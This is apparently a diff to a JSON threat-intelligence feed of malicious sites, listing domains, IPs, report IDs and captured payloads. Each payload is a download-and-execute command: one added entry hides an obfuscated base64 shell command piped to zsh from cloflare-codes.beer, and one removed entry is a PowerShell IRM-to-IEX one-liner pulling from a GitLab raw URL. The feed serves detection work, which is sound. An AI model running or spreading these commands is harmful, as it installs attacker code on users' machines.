@@ -1,5 +1,20 @@
 [
   {
+    "UrlDomain": "nosaraanimalcare.org",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "206.223.180.214"
+    ],
+    "Related": [],
+    "Payload": "_22dc=013a8ef6e4fa;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8yZTAzMjdmNGE1ZjAwNTJjOGNlMzEyMmU0ODYwMzk0Mjk0YTE2NDc4ODRiMDhhMjU4MDMxOTEzNzJlMWU4MTc1Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxg73qtu02dl0oml5lniyqsm",
+    "ScannedAt": "2026-12-09T14:00:17.864000+00:00"
+  },
+  {
     "UrlDomain": "princessdelivery.com",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -983,27 +998,5 @@
     ],
     "ReportId": "cmxets4tj06cm0oml21ruuleo",
     "ScannedAt": "2026-12-08T14:59:34.958000+00:00"
-  },
-  {
-    "UrlDomain": "amusemattebooksanta.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "46.202.177.186"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxeqrlac069o0omls1r8x78e",
-    "ScannedAt": "2026-12-08T13:35:10.779000+00:00"
   }
 ]
